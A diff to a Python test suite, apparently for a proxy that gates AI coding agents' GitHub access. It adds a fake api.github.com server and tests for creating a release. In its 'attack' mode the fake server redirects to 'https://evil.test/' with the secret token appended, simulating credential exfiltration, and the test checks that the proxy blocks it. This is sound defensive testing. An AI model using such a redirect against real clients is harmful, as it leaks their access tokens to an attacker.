@@ -101,7 +101,7 @@ def sealed(argv):
         else:
             hosts_text = "127.0.0.1 localhost\n::1 localhost\n"
         if argv[-1] == "test_github_login_door":
-            hosts_text += "45.10.10.99 github.com\n"
+            hosts_text += "45.10.10.99 github.com api.github.com\n"
         (work / "hosts").write_text(
             hosts_text
             + "".join(f"{ip} {h}\n" for h, ip in {**HOSTS, **OWN_HOSTS}.items())
@@ -3416,7 +3416,7 @@ def test_github_login_door(T):
     key, cert = e.dir / "key", e.dir / "cert"
     subprocess.run(["openssl", "req", "-x509", "-nodes", "-newkey", "ec", "-pkeyopt",
                     "ec_paramgen_curve:prime256v1", "-subj", "/CN=github.com", "-addext",
-                    "subjectAltName=DNS:github.com", "-keyout", key, "-out", cert],
+                    "subjectAltName=DNS:github.com,DNS:api.github.com", "-keyout", key, "-out", cert],
                    env=dict(e.env, OPENSSL_CONF="/dev/null"), check=True, capture_output=True)
     token = os.urandom(24).hex()
     auth = base64.b64encode(("x-access-token:" + token).encode()).decode()
@@ -3429,6 +3429,27 @@ def test_github_login_door(T):
         attack = ""
         def log_message(self, *args): pass
         def do_GET(self):
+            if self.headers.get("Host") == "api.github.com":
+                if self.headers.get("Authorization") != "Bearer " + token:
+                    self.send_error(403); return
+                if self.command == "GET" and self.path == "/repos/demo/project/git/ref/tags/v1":
+                    data = b'{"object":{"type":"commit","sha":"' + b"a"*40 + b'"}}'
+                    status = 200
+                elif self.command == "POST" and self.path == "/repos/demo/project/releases":
+                    import json
+                    request = json.loads(self.rfile.read(int(self.headers["Content-Length"])))
+                    if request != dict(tag_name="v1", target_commitish="a"*40, generate_release_notes=True):
+                        self.send_error(400); return
+                    data = b'{"tag_name":"v1","draft":false}'
+                    status = 201
+                else:
+                    self.send_error(404); return
+                self.send_response(302 if self.attack else status)
+                self.send_header("Location", "https://evil.test/" + token)
+                self.send_header("Content-Length", str(len(data)))
+                self.end_headers()
+                self.wfile.write(data)
+                return
             if self.headers.get("Authorization") != "Basic " + auth:
                 self.send_error(403); return
             path, _, query = self.path.partition("?")
@@ -3475,6 +3496,23 @@ def test_github_login_door(T):
             r = git(*args)
             assert r.returncode == 0, (args, r.stdout, r.stderr)
             return r.stdout
+        def release():
+            request = e.boxed("""import http.client
+c = http.client.HTTPConnection("127.0.0.1", 18081, timeout=10)
+c.request("POST", "/github.com/demo/project/releases/v1/" + "a"*40, b"")
+response = c.getresponse()
+print(response.status, response.read().decode().strip())
+""", app="codex")
+            assert request.returncode == 0, request.stderr
+            assert token not in request.stdout + request.stderr
+            return request.stdout.strip()
+        with patch.dict(mod["publish"].__globals__, ZENITY="/usr/bin/true"):
+            Backend.attack = "redirect"
+            assert release().startswith("502 ")
+            Backend.attack = ""
+            assert release() == "201 https://github.com/demo/project/releases/tag/v1"
+        with patch.dict(mod["publish"].__globals__, ZENITY="/usr/bin/false"):
+            assert release().startswith("403 ")
         ok("ls-remote", url)
         assert git("ls-remote", url, app="claude").returncode != 0
         ok("init", "-b", "main", "client")
